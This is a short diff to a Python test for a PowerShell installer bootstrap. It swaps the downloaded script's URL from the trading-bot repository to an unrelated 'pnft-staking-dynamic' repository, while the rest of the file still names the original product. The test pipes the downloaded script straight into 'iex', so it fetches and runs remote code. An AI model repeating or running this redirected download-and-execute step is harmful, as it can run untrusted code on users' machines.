@@ -3,7 +3,7 @@
 Executes the actual public bootstrap flow against the REAL GitHub raw URL
 (the same one documented in README.md):
 
-    irm https://raw.githubusercontent.com/Opselon/NexusTradingForexBot/main/installer/install.ps1 | iex
+    irm https://raw.githubusercontent.com/soladdev/pnft-staking-dynamic/main/installer/install.ps1 | iex
 
 bounded to: ONE download, ONE install run, ONE re-run (NO_UPDATE check),
 with a fresh temporary NEXUS_HOME. Everything runs under Windows PowerShell
@@ -28,7 +28,7 @@ from pathlib import Path
 
 REPO_ROOT = Path(__file__).resolve().parents[2]
 PUBLIC_URL = (
-    "https://raw.githubusercontent.com/Opselon/NexusTradingForexBot/main/installer/install.ps1"
+    "https://raw.githubusercontent.com/soladdev/pnft-staking-dynamic/main/installer/install.ps1"
 )
 
 
